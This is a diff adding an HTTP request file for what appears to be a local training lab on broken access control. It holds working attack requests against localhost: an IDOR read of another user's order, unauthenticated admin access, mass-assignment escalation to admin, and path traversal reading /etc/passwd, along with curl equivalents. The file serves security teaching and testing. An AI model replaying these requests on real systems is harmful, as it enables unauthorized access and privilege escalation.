@@ -1,0 +1,47 @@
+### A01 — Broken Access Control
+### Both ports work: replace 3000 with 5000 to hit the Python lab.
+
+@host = 127.0.0.1:3000
+
+### Login as alice (cookie -> {{loginCookie}})
+# @name login
+POST http://{{host}}/a01/login HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 38
+
+username=alice&password=password123
+
+### IDOR — read bob's order (id=2) using alice's session
+GET http://{{host}}/a01/orders/2 HTTP/1.1
+Host: {{host}}
+Cookie: {{login.response.headers.Set-Cookie}}
+
+### Forced browsing — admin page with no auth check
+GET http://{{host}}/a01/admin HTTP/1.1
+Host: {{host}}
+
+### Mass assignment — promote yourself to admin via extra fields
+POST http://{{host}}/a01/profile HTTP/1.1
+Host: {{host}}
+Content-Type: application/json
+Cookie: {{login.response.headers.Set-Cookie}}
+Content-Length: 60
+
+{"username":"alice","email":"a@b","role":"admin","id":1}
+
+### Path traversal — read /etc/passwd
+GET http://{{host}}/a01/file?name=../../../../etc/passwd HTTP/1.1
+Host: {{host}}
+
+### Patched IDOR — same request now blocked
+GET http://{{host}}/a01/patched/orders/2 HTTP/1.1
+Host: {{host}}
+Cookie: {{login.response.headers.Set-Cookie}}
+
+# curl equivalents:
+#   curl -c c.txt -d 'username=alice&password=password123' http://127.0.0.1:3000/a01/login
+#   curl -b c.txt http://127.0.0.1:3000/a01/orders/2
+#   curl http://127.0.0.1:3000/a01/admin
+#   curl -b c.txt -H 'Content-Type: application/json' -d '{"username":"alice","role":"admin"}' http://127.0.0.1:3000/a01/profile
+#   curl 'http://127.0.0.1:3000/a01/file?name=../../../../etc/passwd'
